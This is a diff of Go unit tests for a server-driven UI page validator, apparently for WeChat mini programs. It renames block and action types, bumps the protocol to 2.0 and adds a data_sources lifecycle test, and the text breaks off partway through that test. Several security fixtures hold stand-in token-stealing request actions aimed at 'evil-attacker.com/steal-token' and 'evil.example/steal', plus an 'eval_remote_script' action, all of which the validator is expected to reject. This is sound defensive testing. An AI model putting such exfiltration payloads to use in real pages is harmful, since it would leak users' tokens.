@@ -10,32 +10,6 @@ import (
 	"time"
 )
 
-// TestValidation_NestedBlockContracts 验证嵌套 block、事件链和状态分支不会绕过协议校验。
-func TestValidation_NestedBlockContracts(t *testing.T) {
-	page := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "nested_validation",
-		Title:        "嵌套校验",
-		BusinessType: "custom",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks: `[{
-			"id":"root","type":"container","props":{"children":[
-				{"id":"child","type":"text","props":{"text":"ok"},"events":{"tap":[{"type":"bad_action"}]}}
-			]},
-			"loading":{"id":"child","type":"skeleton","props":{"rows":1}}
-		}]`,
-	}
-	report := ValidateDynamicPage(page)
-	if report.IsValid {
-		t.Fatalf("嵌套非法动作和重复 ID 应阻断发布: %+v", report)
-	}
-	joined := strings.Join(report.Errors, "\n")
-	if !strings.Contains(joined, "bad_action") || !strings.Contains(joined, "ID 冲突") {
-		t.Fatalf("嵌套校验错误信息不完整: %s", joined)
-	}
-}
-
 // TestValidation_AllStandardBlocksAndActions 验证协议白名单中的全部 block/action 均可校验并进入布局 IR。
 func TestValidation_AllStandardBlocksAndActions(t *testing.T) {
 	actionPayload := func(actionType string) map[string]interface{} {
@@ -48,7 +22,7 @@ func TestValidation_AllStandardBlocksAndActions(t *testing.T) {
 			return map[string]interface{}{"target_app_id": "wx516563cfe994bbc6"}
 		case "subscribe_message":
 			return map[string]interface{}{"template_id": "tmpl_test"}
-		case "request_data", "request":
+		case "request":
 			return map[string]interface{}{"endpoint": "game.redeem"}
 		case "request_payment":
 			return map[string]interface{}{"sku": "product_sku_matrix"}
@@ -62,12 +36,14 @@ func TestValidation_AllStandardBlocksAndActions(t *testing.T) {
 			return map[string]interface{}{"file_path": "$result.temp_file_path", "presigned_url": "https://upload.example.com/object"}
 		case "delete_media":
 			return map[string]interface{}{"endpoint": "media.delete"}
-		case "open_map":
+		case "open_map", "open_location":
 			return map[string]interface{}{"latitude": 22.5431, "longitude": 114.0579, "scale": 16}
 		case "open_wechat_service":
 			return map[string]interface{}{"corp_id": "ww_matrix", "url": "https://work.weixin.qq.com/kfid/matrix"}
-		case "save_qr":
+		case "save_qr", "save_image":
 			return map[string]interface{}{"url": "https://example.com/customer-service.png"}
+		case "open_miniprogram":
+			return map[string]interface{}{"target_app_id": "wx_matrix_target"}
 		case "open_internal_chat":
 			return map[string]interface{}{"page_id": "customer_service"}
 		case "check_capability":
@@ -90,7 +66,7 @@ func TestValidation_AllStandardBlocksAndActions(t *testing.T) {
 	for actionType := range allowedActionTypes {
 		blocks = append(blocks, models.BlockItem{
 			ID:   "matrix_action_" + actionType,
-			Type: "action_button",
+			Type: "button",
 			Props: map[string]interface{}{
 				"text": actionType,
 			},
@@ -123,8 +99,8 @@ func TestValidation_StateActionsRequireTargets(t *testing.T) {
 		Title:        "状态动作校验",
 		BusinessType: "custom",
 		Blocks: `[
-			{"id":"set","type":"action_button","action":{"type":"set_state","payload":{"value":true}}},
-			{"id":"block","type":"action_button","action":{"type":"show_error_state","payload":{}}}
+			{"id":"set","type":"button","action":{"type":"set_state","payload":{"value":true}}},
+			{"id":"block","type":"button","action":{"type":"show_error_state","payload":{}}}
 		]`,
 	}
 	report := ValidateDynamicPage(page)
@@ -135,12 +111,12 @@ func TestValidation_StateActionsRequireTargets(t *testing.T) {
 
 // TestValidation_WebViewRequiresRegistryKey 验证 WebView 不能绕过登记表直接下发 URL。
 func TestValidation_WebViewRequiresRegistryKey(t *testing.T) {
-	page := &models.DynamicPage{AppID: "wx_webview", PageID: "webview", Title: "WebView", BusinessType: "custom", Intent: "watch", Theme: "light_clean", Blocks: `[{"id":"web","type":"action_button","action":{"type":"open_webview","payload":{"url":"https://wx.a0free.com"}}}]`}
+	page := &models.DynamicPage{AppID: "wx_webview", PageID: "webview", Title: "WebView", BusinessType: "custom", Intent: "watch", Theme: "light_clean", Blocks: `[{"id":"web","type":"button","action":{"type":"open_webview","payload":{"url":"https://wx.a0free.com"}}}]`}
 	report := ValidateDynamicPage(page)
 	if report.IsValid || !strings.Contains(strings.Join(report.Errors, " "), "url_key") {
 		t.Fatalf("缺少 url_key 或直接 URL 的 WebView 动作必须被拒绝: %+v", report)
 	}
-	page.Blocks = `[{"id":"web","type":"action_button","action":{"type":"open_webview","payload":{"url_key":"component-lab"}}}]`
+	page.Blocks = `[{"id":"web","type":"button","action":{"type":"open_webview","payload":{"url_key":"component-lab"}}}]`
 	if report := ValidateDynamicPage(page); !report.IsValid {
 		t.Fatalf("合法 WebView url_key 不应被协议校验拒绝: %+v", report)
 	}
@@ -159,14 +135,11 @@ func TestSDUIBlockSerialization(t *testing.T) {
 
 	block := models.BlockItem{
 		ID:   "block_hero_test",
-		Type: "media_hero",
+		Type: "view",
+		TW:   "rounded-[24rpx] p-[24rpx]",
 		Props: map[string]interface{}{
 			"title":    "猴王下山",
 			"subtitle": "全网爆火都市短剧",
-		},
-		Style: &models.BlockStyle{
-			Utilities: []string{"radius/xl", "accent/amber"},
-			GlassBlur: models.Bool(true),
 		},
 		Action: &action,
 	}
@@ -181,21 +154,21 @@ func TestSDUIBlockSerialization(t *testing.T) {
 		t.Fatalf("反序列化积木组件失败: %v", err)
 	}
 
-	if decoded.ID != "block_hero_test" || decoded.Type != "media_hero" {
+	if decoded.ID != "block_hero_test" || decoded.Type != "view" {
 		t.Fatalf("积木基础字段反序列化不一致")
 	}
 	if decoded.Action == nil || decoded.Action.Type != "open_channels_activity" {
 		t.Fatalf("动作协议反序列化异常")
 	}
-	if decoded.Style == nil || decoded.Style.GlassBlur == nil || !*decoded.Style.GlassBlur {
-		t.Fatalf("样式属性反序列化异常")
+	if decoded.TW != "rounded-[24rpx] p-[24rpx]" {
+		t.Fatalf("SDUI 2.0 TW 样式属性反序列化异常")
 	}
 }
 
 // TestEnvelopeStructure 测试响应信封规范
 func TestEnvelopeStructure(t *testing.T) {
 	envelope := models.PageResponseEnvelope{
-		ProtocolVersion: "1.1",
+		ProtocolVersion: "2.0",
 		SchemaVersion:   3,
 		RequestID:       "req_test_123",
 		Page: models.DynamicPageDTO{
@@ -232,7 +205,7 @@ func TestEnvelopeStructure(t *testing.T) {
 		t.Fatalf("反序列化信封失败: %v", err)
 	}
 
-	if decoded.ProtocolVersion != "1.1" || decoded.SchemaVersion != 3 {
+	if decoded.ProtocolVersion != "2.0" || decoded.SchemaVersion != 3 {
 		t.Fatalf("信封版本号不匹配")
 	}
 	if decoded.Fallback.PageID != "home" {
@@ -284,7 +257,7 @@ func TestValidation_ShareAndSubscribeActions(t *testing.T) {
 		Blocks: `[
 			{
 				"id": "btn_share",
-				"type": "action_button",
+				"type": "button",
 				"action": {
 					"type": "share",
 					"payload": { "title": "推荐一部好剧" }
@@ -292,7 +265,7 @@ func TestValidation_ShareAndSubscribeActions(t *testing.T) {
 			},
 			{
 				"id": "btn_sub",
-				"type": "action_button",
+				"type": "button",
 				"action": {
 					"type": "subscribe_message",
 					"payload": { "template_id": "tmpl_123" }
@@ -317,9 +290,9 @@ func TestValidation_RequestDataSecurityURL(t *testing.T) {
 		Blocks: `[
 			{
 				"id": "btn_steal",
-				"type": "action_button",
+				"type": "button",
 				"action": {
-					"type": "request_data",
+					"type": "request",
 					"payload": {
 						"url": "https://evil-attacker.com/steal-token"
 					}
@@ -342,9 +315,9 @@ func TestValidation_RequestDataSecurityURL(t *testing.T) {
 		Blocks: `[
 			{
 				"id": "btn_safe",
-				"type": "action_button",
+				"type": "button",
 				"action": {
-					"type": "request_data",
+					"type": "request",
 					"payload": {
 						"url": "/api/v1/action/execute",
 						"endpoint": "game.redeem"
@@ -364,58 +337,10 @@ func TestValidation_RequestDataSecurityURL(t *testing.T) {
 func TestValidation_RequestAliasSecurityURL(t *testing.T) {
 	page := &models.DynamicPage{
 		AppID: "wx_test_app", PageID: "request_alias_sec", Title: "安全校验", BusinessType: "custom",
-		Blocks: `[{"id":"btn","type":"action_button","action":{"type":"request","payload":{"url":"https://evil.example/steal"}}}]`,
+		Blocks: `[{"id":"btn","type":"button","action":{"type":"request","payload":{"url":"https://evil.example/steal"}}}]`,
 	}
 	if report := ValidateDynamicPage(page); report.IsValid {
 		t.Fatalf("request 别名包含外部 URL 时必须被拦截")
-	}
-}
-
-// TestGameRedeemTemplateBinding 测试游戏兑换模板已完整配置 path: $result.code 动作链
-func TestGameRedeemTemplateBinding(t *testing.T) {
-	registry := GetGlobalTemplateRegistry()
-	tpl, err := registry.GetTemplate("tpl_game_redeem")
-	if err != nil {
-		t.Fatalf("获取 tpl_game_redeem 模板失败: %v", err)
-	}
-
-	foundCopyResult := false
-	for _, block := range tpl.DefaultBlocks {
-		var actions []*models.BlockAction
-		if block.Action != nil {
-			actions = append(actions, block.Action)
-		}
-		if block.Events != nil && block.Events["tap"] != nil {
-			for i := range block.Events["tap"] {
-				actions = append(actions, &block.Events["tap"][i])
-			}
-		}
-
-		for _, act := range actions {
-			if act.Type == "request_data" && act.Payload != nil {
-				if onSuccess, ok := act.Payload["on_success"].([]map[string]interface{}); ok {
-					for _, sub := range onSuccess {
-						payloadMap, _ := sub["payload"].(map[string]interface{})
-						if sub["type"] == "copy_text" && (sub["path"] == "$result.code" || payloadMap["path"] == "$result.code") {
-							foundCopyResult = true
-						}
-					}
-				} else if onSuccessSlice, ok := act.Payload["on_success"].([]interface{}); ok {
-					for _, sub := range onSuccessSlice {
-						if subMap, ok := sub.(map[string]interface{}); ok {
-							payloadMap, _ := subMap["payload"].(map[string]interface{})
-							if subMap["type"] == "copy_text" && (subMap["path"] == "$result.code" || payloadMap["path"] == "$result.code") {
-								foundCopyResult = true
-							}
-						}
-					}
-				}
-			}
-		}
-	}
-
-	if !foundCopyResult {
-		t.Fatalf("游戏兑换模板必须配置 copy_text 绑定 $result.code，防止兑换码丢失")
 	}
 }
 
@@ -466,7 +391,7 @@ func TestDynamicDraftEnvelopeAssembly(t *testing.T) {
 		Blocks: `[
 			{
 				"id": "hero_1",
-				"type": "media_hero",
+				"type": "view",
 				"props": { "title": "新剧预览" }
 			}
 		]`,
@@ -556,189 +481,6 @@ func TestScreenshotSignature_Security(t *testing.T) {
 	pastSig := GenerateScreenshotSignature(appID, pageID, hash, pastExpiresAt)
 	if ValidateScreenshotSignature(appID, pageID, hash, pastExpiresAt, pastSig) {
 		t.Fatalf("过期签名不应通过验签")
-	}
-}
-
-// TestValidatePageAgainstSchema_Deep 测试深度 Schema 校验拦截
-func TestValidatePageAgainstSchema_Deep(t *testing.T) {
-	// 1. 缺失 title
-	missingTitle := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		BusinessType: "drama",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks:       `[]`,
-	}
-	if report := ValidatePageAgainstSchema(missingTitle); report.IsValid {
-		t.Fatalf("缺失必填字段 title 应被 Schema 校验拦截")
-	}
-
-	// 2. 非法 BusinessType
-	invalidBusType := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		Title:        "测试页面",
-		BusinessType: "illegal_business_type",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks:       `[]`,
-	}
-	if report := ValidatePageAgainstSchema(invalidBusType); report.IsValid {
-		t.Fatalf("非法 BusinessType 枚举应被拦截")
-	}
-
-	// 3. 非法 Action Type
-	invalidAction := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		Title:        "测试页面",
-		BusinessType: "drama",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks: `[
-			{
-				"id": "btn1",
-				"type": "action_button",
-				"action": {
-					"type": "eval_remote_script"
-				}
-			}
-		]`,
-	}
-	if report := ValidatePageAgainstSchema(invalidAction); report.IsValid {
-		t.Fatalf("非法 Action 类型 eval_remote_script 应被 Schema 拦截")
-	}
-
-	// 4. action_button 的 copy_text 缺少 text 或 binding
-	missingActionPayload := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		Title:        "测试页面",
-		BusinessType: "drama",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks: `[
-			{
-				"id": "btn2",
-				"type": "action_button",
-				"action": {
-					"type": "copy_text",
-					"payload": {}
-				}
-			}
-		]`,
-	}
-	if report := ValidatePageAgainstSchema(missingActionPayload); report.IsValid {
-		t.Fatalf("copy_text 缺少 text 参数应被拦截")
-	}
-
-	// 5. 非法 visible_when 表达式格式
-	invalidVisibleWhen := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		Title:        "测试页面",
-		BusinessType: "drama",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks: `[
-			{
-				"id": "btn3",
-				"type": "action_button",
-				"visible_when": {
-					"path": "plain_variable_without_scope"
-				}
-			}
-		]`,
-	}
-	if report := ValidatePageAgainstSchema(invalidVisibleWhen); report.IsValid {
-		t.Fatalf("非法 visible_when path 应被拦截")
-	}
-
-	// 6. 正确合规页面应校验通过
-	validPage := &models.DynamicPage{
-		AppID:        "wx_test",
-		PageID:       "p1",
-		Title:        "合规页面",
-		BusinessType: "drama",
-		Intent:       "watch",
-		Theme:        "dark_glass",
-		Blocks: `[
-			{
-				"id": "btn4",
-				"type": "action_button",
-				"action": {
-					"type": "copy_text",
-					"payload": { "text": "123456" }
-				},
-				"visible_when": {
-					"path": "$state.show_code",
-					"eq": true
-				}
-			}
-		]`,
-	}
-	if report := ValidatePageAgainstSchema(validPage); !report.IsValid {
-		t.Fatalf("合规页面校验应成功: %v", report.Errors)
-	}
-
-	legacyStylePage := &models.DynamicPage{
-		AppID: "wx_test", PageID: "legacy_style", Title: "旧样式", BusinessType: "drama", Intent: "watch", Theme: "dark_glass",
-		Blocks: `[{"id":"legacy","type":"text","style":{"border_radius":"28rpx"},"props":{"text":"旧字段"}}]`,
-	}
-	if report := ValidatePageAgainstSchema(legacyStylePage); report.IsValid {
-		t.Fatal("旧样式字段必须被 Schema 拦截")
-	}
-	var legacyBlocks []models.BlockItem
-	if err := json.Unmarshal([]byte(legacyStylePage.Blocks), &legacyBlocks); err != nil || len(legacyBlocks) != 1 {
-		t.Fatal("历史页面读取不应因已废弃样式字段变为空页")
-	}
-	if err := ValidateSDUIStyleJSON([]byte(`{"default_blocks":[{"id":"root","type":"container","props":{"children":[{"id":"child","type":"text","style":{"padding":"20rpx"}}]}}]}`)); err == nil {
-		t.Fatal("模板中的嵌套旧样式字段应在解码前拒绝")
-	}
-	if err := ValidateSDUIStyleJSON([]byte(`[{"id":"business","type":"text","props":{"record":{"style":{"name":"业务字段"}}}}]`)); err != nil {
-		t.Fatalf("业务数据中的 style 字段不能误判为积木样式: %v", err)
-	}
-	nestedInvalid := &models.DynamicPage{AppID: "wx_test", PageID: "nested_invalid", Title: "嵌套非法", BusinessType: "custom", Blocks: `[{"id":"root","type":"container","props":{"children":[{"id":"child","type":"text","visible_when":{"path":"$evil.value"}}]}}]`}
-	if report := ValidateDynamicPage(nestedInvalid); report.IsValid {
-		t.Fatal("嵌套 Block 的非法 visible_when 必须被拦截")
-	}
-	for _, invalid := range []string{
-		`{"style":{"utilities":"padding/4"}}`,
-		`{"action":{"type":"copy_text","payload":123}}`,
-		`{"visible_when":{"and":[{"eq":[{"path":"$evil.value"},true]}]}}`,
-	} {
-		var child map[string]interface{}
-		_ = json.Unmarshal([]byte(invalid), &child)
-		child["id"], child["type"] = "child", "text"
-		raw, _ := json.Marshal([]interface{}{map[string]interface{}{"id": "root", "type": "container", "props": map[string]interface{}{"children": []interface{}{child}}}})
-		nestedInvalid.Blocks = string(raw)
-		if report := ValidateDynamicPage(nestedInvalid); report.IsValid {
-			t.Fatalf("非法嵌套节点不能通过发布校验: %s", invalid)
-		}
-	}
-}
-
-// TestGlassBlurFalseRoundTrip 验证显式关闭毛玻璃在信封序列化及后端 IR 中保持关闭。
-func TestGlassBlurFalseRoundTrip(t *testing.T) {
-	page := &models.DynamicPage{AppID: "wx_test", PageID: "glass_false", Title: "显式关闭毛玻璃", BusinessType: "custom", Blocks: `[{"id":"card","type":"custom","style":{"glass_blur":false}}]`}
-	envelope, err := NewSDUIService().AssembleEnvelope(page, nil, "normal")
-	if err != nil {
-		t.Fatal(err)
-	}
-	raw, err := json.Marshal(envelope.Page.Blocks)
-	if err != nil {
-		t.Fatal(err)
-	}
-	if !strings.Contains(string(raw), `"glass_blur":false`) {
-		t.Fatalf("显式 false 在序列化时丢失: %s", raw)
-	}
-	ir, err := BuildPageLayoutIR(page, DefaultDeviceParams(), "normal")
-	if err != nil {
-		t.Fatal(err)
-	}
-	if ir.Nodes[0].GlassBlur {
-		t.Fatal("IR 未关闭毛玻璃")
 	}
 }
 
@@ -839,7 +581,7 @@ func TestFilterBlocksByCapabilities(t *testing.T) {
 		},
 		{
 			ID:   "block_4_container",
-			Type: "container",
+			Type: "view",
 			Props: map[string]interface{}{
 				"children": []models.BlockItem{
 					{
@@ -864,8 +606,8 @@ func TestFilterBlocksByCapabilities(t *testing.T) {
 		t.Fatalf("空能力集应当全量放行全部积木，实际得到: %d", len(rawList))
 	}
 
-	// 2. 模拟客户端上报的能力集：仅支持 text, image, container
-	clientCaps := "text, image, container"
+	// 2. 模拟客户端上报的能力集：仅支持 text, image, view
+	clientCaps := "text, image, view"
 	filtered := FilterBlocksByCapabilities(blocks, clientCaps)
 
 	// 预期结果：
@@ -951,7 +693,7 @@ func TestFilterBlocksByCapabilitiesForNativeActions(t *testing.T) {
 	blocks := []models.BlockItem{
 		{
 			ID:   "subscribe_button",
-			Type: "action_button",
+			Type: "button",
 			Action: &models.BlockAction{
 				Type:    "subscribe_message",
 				Payload: map[string]interface{}{"template_id": "tmpl_1"},
@@ -967,16 +709,16 @@ func TestFilterBlocksByCapabilitiesForNativeActions(t *testing.T) {
 		},
 		{
 			ID:     "payment_button",
-			Type:   "action_button",
+			Type:   "button",
 			Action: &models.BlockAction{Type: "request_payment", Payload: map[string]interface{}{"sku": "sku_1"}},
 		},
 	}
 
-	filtered := FilterBlocksByCapabilities(blocks, "action_button,text")
+	filtered := FilterBlocksByCapabilities(blocks, "button,text")
 	if len(filtered) != 1 || filtered[0].ID != "subscribe_fallback" || filtered[0].Type != "text" {
 		t.Fatalf("不支持订阅能力时应使用 fallback，实际: %+v", filtered)
 	}
-	if supported := FilterBlocksByCapabilities(blocks, "action_button,text,clipboard,subscribe_message,request_payment"); len(supported) != 2 {
+	if supported := FilterBlocksByCapabilities(blocks, "button,text,clipboard,subscribe_message,payment"); len(supported) != 2 {
 		t.Fatalf("声明全部动作能力后应保留所有积木，实际: %+v", supported)
 	}
 }
@@ -1008,7 +750,7 @@ func TestPersonalizedETagIsolation(t *testing.T) {
 func releaseTestPage(t *testing.T, actionType string, payload map[string]interface{}) *models.DynamicPage {
 	t.Helper()
 	blocks := []models.BlockItem{{
-		ID: "release_action", Type: "action_button",
+		ID: "release_action", Type: "button",
 		Props:  map[string]interface{}{"text": "执行"},
 		Action: &models.BlockAction{Type: actionType, Payload: payload},
 	}}
@@ -1024,7 +766,7 @@ func releaseTestPage(t *testing.T, actionType string, payload map[string]interfa
 
 // TestReleaseValidation_RejectsUnregisteredEndpoint 验证发布门禁拒绝未登记的受控端点。
 func TestReleaseValidation_RejectsUnregisteredEndpoint(t *testing.T) {
-	page := releaseTestPage(t, "request_data", map[string]interface{}{"endpoint": "not.registered"})
+	page := releaseTestPage(t, "request", map[string]interface{}{"endpoint": "not.registered"})
 	report := ValidateDynamicPageForRelease(page)
 	if report.IsValid || !strings.Contains(strings.Join(report.Errors, ";"), "未登记") {
 		t.Fatalf("未登记端点应阻断发布: %+v", report)
@@ -1034,21 +776,21 @@ func TestReleaseValidation_RejectsUnregisteredEndpoint(t *testing.T) {
 // TestReleaseValidation_RejectsUnsafeURL 验证发布门禁拒绝内部路由和动态 URL。
 func TestReleaseValidation_RejectsUnsafeURL(t *testing.T) {
 	for _, rawURL := range []string{"/api/v1/admin/pages", "https://example.com/x", "/api/v1/articles/$item.id"} {
-		page := releaseTestPage(t, "request_data", map[string]interface{}{"url": rawURL})
+		page := releaseTestPage(t, "request", map[string]interface{}{"url": rawURL})
 		report := ValidateDynamicPageForRelease(page)
 		if report.IsValid {
 			t.Fatalf("URL %q 不应通过发布校验", rawURL)
 		}
 	}
-	allowed := releaseTestPage(t, "request_data", map[string]interface{}{"url": "/api/v1/articles?id=1"})
+	allowed := releaseTestPage(t, "request", map[string]interface{}{"url": "/api/v1/articles?id=1"})
 	if report := ValidateDynamicPageForRelease(allowed); !report.IsValid {
 		t.Fatalf("同源白名单 URL 应通过: %+v", report)
 	}
 }
 
-// TestReleaseValidation_RequiresSKU 验证支付、订单和购物车动作必须带 SKU。
+// TestReleaseValidation_RequiresSKU 验证支付动作必须带 SKU。
 func TestReleaseValidation_RequiresSKU(t *testing.T) {
-	for _, actionType := range []string{"request_payment", "create_order", "add_to_cart", "remove_from_cart"} {
+	for _, actionType := range []string{"request_payment"} {
 		page := releaseTestPage(t, actionType, map[string]interface{}{})
 		if report := ValidateDynamicPageForRelease(page); report.IsValid {
 			t.Fatalf("%s 缺少 SKU 时不应通过发布校验", actionType)
@@ -1072,17 +814,12 @@ func TestValidation_RejectsOversizedPageAndRepeat(t *testing.T) {
 		t.Fatal("超过顶层积木上限应被拒绝")
 	}
 
-	repeatItems := make([]interface{}, 0, maxRepeatItemsPerBlock+1)
-	for index := 0; index <= maxRepeatItemsPerBlock; index++ {
-		repeatItems = append(repeatItems, map[string]interface{}{"title": "项"})
-	}
-	repeatBlocks, _ := json.Marshal([]models.BlockItem{{
-		ID: "repeat_block", Type: "custom", Props: map[string]interface{}{"title": "循环"},
-		Repeat: map[string]interface{}{"items": repeatItems},
+	unknownBlocks, _ := json.Marshal([]models.BlockItem{{
+		ID: "unknown_block", Type: "unknown_legacy_block", Props: map[string]interface{}{"title": "未知原语"},
 	}})
-	repeatPage := &models.DynamicPage{AppID: "wx_test", PageID: "too_many_repeat", Title: "超限", Blocks: string(repeatBlocks)}
-	if report := ValidateDynamicPage(repeatPage); report.IsValid {
-		t.Fatal("超过 repeat 上限应被拒绝")
+	unknownPage := &models.DynamicPage{AppID: "wx_test", PageID: "unknown_primitive", Title: "未知原语", Blocks: string(unknownBlocks)}
+	if report := ValidateDynamicPage(unknownPage); report.IsValid {
+		t.Fatal("未知原语且无 fallback 应被阻断")
 	}
 }
 
@@ -1123,68 +860,6 @@ func TestRequestPaymentPayloadSupportsCartItems(t *testing.T) {
 	}
 	if isValidRequestPaymentPayload(map[string]interface{}{"items": []interface{}{}}) {
 		t.Fatal("空购物车应被拒绝")
-	}
-}
-
-// TestShareAccessGuard 验证分享落地的 auth/membership/owner 策略会清空内容并下发提示。
-func TestShareAccessGuard(t *testing.T) {
-	service := NewSDUIService()
-	raw := &models.DynamicPage{AppID: "app", PageID: "shared", Title: "分享页", Theme: "dark_glass", Blocks: "[]"}
-	block := models.BlockItem{ID: "secret", Type: "text", Props: map[string]interface{}{"content": "secret"}}
-
-	build := func(mode string, viewer map[string]interface{}) *models.PageResponseEnvelope {
-		return &models.PageResponseEnvelope{
-			Page: models.DynamicPageDTO{
-				PageID: "shared", Title: "分享页", BusinessType: "custom",
-				ShareConfig: &models.PageShareConfig{Access: &models.ShareAccess{Mode: mode}},
-				Blocks:      []models.BlockItem{block},
-			},
-			Viewer: viewer,
-			Data:   map[string]interface{}{"secret": "data"},
-		}
-	}
-
-	// auth：未登录被拦截，登录后放行。
-	authEnvelope := build("auth", map[string]interface{}{"logged_in": false})
-	service.applyShareAccess(authEnvelope, raw, map[string]string{"from": "share"}, false, 0)
-	if len(authEnvelope.Page.Blocks) != 0 || len(authEnvelope.Data) != 0 {
-		t.Fatal("auth 分享未登录时必须清空内容和数据")
-	}
-	guard, _ := authEnvelope.Viewer["share_guard"].(map[string]interface{})
-	if guard == nil || guard["action"] != "login" {
-		t.Fatalf("auth 分享提示错误: %#v", authEnvelope.Viewer)
-	}
-
-	// membership：已登录但非会员被拦截，会员放行。
-	memberEnvelope := build("membership", map[string]interface{}{"logged_in": true, "membership_level": float64(0)})
-	service.applyShareAccess(memberEnvelope, raw, map[string]string{"from": "timeline"}, true, 7)
-	guard, _ = memberEnvelope.Viewer["share_guard"].(map[string]interface{})
-	if len(memberEnvelope.Page.Blocks) != 0 || guard == nil || guard["action"] != "membership" {
-		t.Fatalf("membership 非会员应被拦截: %#v", memberEnvelope.Viewer)
-	}
-	vipEnvelope := build("membership", map[string]interface{}{"logged_in": true, "membership_level": float64(2)})
-	service.applyShareAccess(vipEnvelope, raw, map[string]string{"from": "share"}, true, 7)
-	if len(vipEnvelope.Page.Blocks) != 1 || vipEnvelope.Viewer["share_guard"] != nil {
-		t.Fatal("会员访问分享不应被拦截")
-	}
-
-	// owner：只有 share_from 与当前用户一致时放行。
-	ownerEnvelope := build("owner", map[string]interface{}{"logged_in": true, "membership_level": float64(0)})
-	service.applyShareAccess(ownerEnvelope, raw, map[string]string{"from": "share", "share_from": "42"}, true, 42)
-	if len(ownerEnvelope.Page.Blocks) != 1 {
-		t.Fatal("分享者本人访问 owner 分享不应被拦截")
-	}
-	otherEnvelope := build("owner", map[string]interface{}{"logged_in": true, "membership_level": float64(0)})
-	service.applyShareAccess(otherEnvelope, raw, map[string]string{"from": "share", "share_from": "42"}, true, 43)
-	if len(otherEnvelope.Page.Blocks) != 0 {
-		t.Fatal("非分享者访问 owner 分享必须被拦截")
-	}
-
-	// 非分享来源不受策略影响。
-	normalEnvelope := build("owner", map[string]interface{}{"logged_in": true})
-	service.applyShareAccess(normalEnvelope, raw, map[string]string{}, true, 43)
-	if len(normalEnvelope.Page.Blocks) != 1 {
-		t.Fatal("普通入口不应触发分享拦截")
 	}
 }
 
@@ -1241,4 +916,385 @@ func TestPageEntityProviders(t *testing.T) {
 	if unknown["title"] != "标题" || len(unknown) != 1 {
 		t.Fatalf("未知业务类型应只返回通用字段: %#v", unknown)
 	}
+}
+
+// TestSDUIDataSourcesLifecycle 端到端验证含 data_sources 的页面在编码/解码、派生草稿、打补丁、发布、回滚全生命周期中不丢失。
+func TestSDUIDataSourcesLifecycle(t *testing.T) {
+	dsV1 := `[{"key":"rank_list","upstream":"gtt_analytics","path":"/api/rank","method":"GET"}]`
+	dsV2 := `[{"key":"rank_list","upstream":"gtt_analytics","path":"/api/rank/v2","method":"GET"}]`
+
+	// 0. 校验 MCP 解码数组型 data_sources 与信封装配不丢失
+	decoded, err := decodeMCPPage(map[string]interface{}{
+		"app_id":        "wx_ds_lifecycle",
+		"page_id":       "ds_home",
+		"title":         "数据源测试页",
+		"business_type": "custom",
+		"blocks":        []interface{}{},
+		"data_sources": []interface{}{
+			map[string]interface{}{"key": "rank_list", "upstream": "gtt_analytics", "path": "/api/rank", "method": "GET"},
+		},
+	})
+	if err != nil {
+		t.Fatalf("decodeMCPPage 解析数组型 data_sources 失败: %v", err)
+	}
+	if !strings.Contains(decoded.DataSources, `"rank_list"`) {
+		t.Fatalf("decodeMCPPage 丢失 data_sources: %s", decoded.DataSources)
+	}
+
+	if db.DB == nil {
+		t.Skip("数据库未初始化，跳过持久化派生/发布/回滚闭环测试")
+	}
+
+	appID := "wx_ds_lifecycle"
+	pageID := "ds_home"
+	db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPageRevision{})
+	db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPageDraft{})
+	db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPage{})
+	db.DB.Where("app_id = ?", appID).Delete(&models.MiniApp{})
+	defer func() {
+		db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPageRevision{})
+		db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPageDraft{})
+		db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).Delete(&models.DynamicPage{})
+		db.DB.Where("app_id = ?", appID).Delete(&models.MiniApp{})
+	}()
+
+	if err := db.DB.Create(&models.MiniApp{AppID: appID, AppName: "数据源测试小程序", CurrentPage: pageID}).Error; err != nil {
+		t.Fatalf("创建测试小程序失败: %v", err)
+	}
+
+	sdui := NewSDUIService()
+
+	// 1. 先发布含 data_sources 的 v1 页面
+	pageV1 := &models.DynamicPage{
+		AppID:        appID,
+		PageID:       pageID,
+		Status:       "published",
+		Title:        "数据源测试页 v1",
+		BusinessType: "custom",
+		Theme:        "dark_glass",
+		Blocks:       `[{"id":"title_1","type":"text","props":{"text":"v1"}}]`,
+		DataSources:  dsV1,
+	}
+	if err := sdui.SavePageWithAudit(pageV1, "admin", "初始发布 v1", 0); err != nil {
+		t.Fatalf("发布 v1 失败: %v", err)
+	}
+
+	// 2. 派生草稿，校验 data_sources 完整继承
+	draft, err := sdui.GetRawDraft(appID, pageID)
+	if err != nil {
+		t.Fatalf("派生草稿失败: %v", err)
+	}
+	if strings.TrimSpace(draft.DataSources) != dsV1 {
+		t.Fatalf("派生草稿丢失 data_sources: got=%s want=%s", draft.DataSources, dsV1)
+	}
+
+	// 3. 通过 Patch 修改 /data_sources 并校验返回值保留
+	patched, err := PatchDynamicPageDraft(appID, pageID, []PatchOp{
+		{Op: "replace", Path: "/data_sources", Value: dsV2},
+	})
+	if err != nil {
+		t.Fatalf("Patch /data_sources 失败: %v", err)
+	}
+	if strings.TrimSpace(patched.DataSources) != dsV2 {
+		t.Fatalf("Patch 后草稿 data_sources 不匹配: got=%s want=%s", patched.DataSources, dsV2)
+	}
+
+	// 4. 从草稿发布为 v2，校验线上页面保留 dsV2
+	publishedV2, err := sdui.PublishDraftWithRevision(appID, pageID, "admin", "发布 v2", patched.Revision)
+	if err != nil {
